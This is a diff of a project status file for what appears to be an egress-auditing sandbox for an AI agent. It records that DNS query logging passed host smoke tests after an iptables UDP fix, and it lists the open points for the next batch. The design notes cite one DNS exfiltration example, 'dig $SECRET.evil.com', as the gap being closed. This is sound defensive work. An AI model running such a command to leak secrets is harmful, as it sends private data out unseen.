@@ -6,24 +6,35 @@
 - **Start Date**: 2026-08-11T13:36:55Z
 - **Last Updated**: 2026-11-17
 - **Branch**: `feature/audit-inception`
-- **Current Stage**: CONSTRUCTION — completion plan, **Batch 3 (DNS logging)
-  committed; first host smoke 35/39 → fix committed; awaiting the re-run**
+- **Current Stage**: CONSTRUCTION — completion plan, **Batch 3 done and
+  live-verified (2026-11-17, host smoke 40/40); Batch 4 (before merge) next**
 
-## ▶ RESUME POINT (next session) — Batch 3 host smoke re-run
+## ▶ RESUME POINT (next session) — start Batch 4 (before merge)
 
-**Host smoke run 1 (2026-11-17, Docker 29.2.1): `audit-batch3.sh` 35/39,
-`audit-batch2.sh` 30/30.** Verified live: healthy gateway (DNS healthcheck),
-:53 jumps first in nat OUTPUT ahead of DOCKER_OUTPUT, UDP+TCP to 127.0.0.11,
-TCP to 1.1.1.1 and forwarded TXT answered and logged, provider lookups
-logged, no healthcheck queries logged, blocked dns=0, chain verifies;
-**`--air-gap` has no DNS leak** on Docker 29.2.1 (internal network does not
-resolve external names) → plain `--air-gap` needs no change. The 4 FAILs
-were one bug: UDP :53 to an outside resolver got EPERM (blocked udp=2): the
-filter's `-o` is fixed before nat rewrites the destination, so the
-redirected packet missed the lo ACCEPT. Fixed by an explicit ACCEPT for udp
-to 127.0.0.1:${DNS_PORT} (commit after `b88a589`). Next: the user re-runs
-`tests/smoke/audit-batch3.sh` (expect 40/40); on PASS, Batch 3 is done →
-Batch 4.
+**State (2026-11-17):** Batch 3 is committed and live-verified: re-run of
+`tests/smoke/audit-batch3.sh` 40/40 and `audit-batch2.sh` with no FAILs
+(Docker 29.2.1). No approval gate for Batch 4 (plan approved). See the
+COMPLETION PLAN's Batch 4 section; open points to settle there:
+- `--air-gap --audit` zero-egress: since Batch 3 every DNS query is logged,
+  even one that cannot resolve on the internal network, and a log with DNS
+  queries is no longer summarised as "zero-egress". Decide what the
+  zero-egress statement should mean then (e.g. "0 connections; N DNS
+  queries, none resolved") before writing that live gate.
+- decrypt-mode :80/:443 scoping is still not live-verified (Batch 2 note).
+
+### Batch 3 result (2026-11-17)
+
+Run 1: 35/39 — UDP :53 to an outside resolver got EPERM (the filter's `-o`
+is fixed before nat rewrites the destination, so the redirected packet
+missed the lo ACCEPT; blocked udp=2). Fixed in `73f0f1a` (explicit ACCEPT
+for udp to 127.0.0.1:${DNS_PORT}). Run 2: **40/40**. Verified live: healthy
+gateway via the DNS healthcheck; :53 jumps ahead of DOCKER_OUTPUT; the
+listener ACCEPT and the 127.0.0.11 backstop; libc, UDP+TCP to 127.0.0.11 and
+to 1.1.1.1, and a forwarded TXT all answered and logged by name; provider
+lookups logged; no healthcheck queries logged; blocked dns=0; summary lists
+the names; 32-record chain verifies; clean teardown. **No `--air-gap` DNS
+leak** on Docker 29.2.1 (an internal network does not resolve external
+names), so plain `--air-gap` needs no change.
 
 ### Batch 3 implementation notes (2026-11-17)
 
@@ -340,10 +351,10 @@ location (issue 2) and support concurrent sessions. Batches in order:
 - Update `--help`/README "ALL egress" wording to the precise guarantee.
 
 **Batch 3 — DNS logging (the hard one; biggest remaining hole):**
-- **Progress (2026-11-17):** implemented and committed (`cd3b8f5`, `0cdad02`,
-  `c30c1d3`, `4f3635c`); dev checks green; awaiting the host smoke runs
-  (`tests/smoke/audit-batch3.sh`, then `audit-batch2.sh`). Details in the
-  RESUME POINT at the top.
+- **Progress (2026-11-17):** done and **live-verified** (host smoke
+  `audit-batch3.sh` 40/40 after the `73f0f1a` UDP fix; `audit-batch2.sh`
+  clean). Commits `cd3b8f5`, `0cdad02`, `c30c1d3`, `4f3635c`, `73f0f1a`.
+  `--air-gap` DNS leak check: none on Docker 29.2.1.
 - The agent resolves via Docker's embedded resolver 127.0.0.11; Docker's own nat
   OUTPUT DNAT runs before our appended rules and dockerd does the upstream lookup,
   so DNS never touches mitmproxy → `dig $SECRET.evil.com` exfiltrates unlogged.
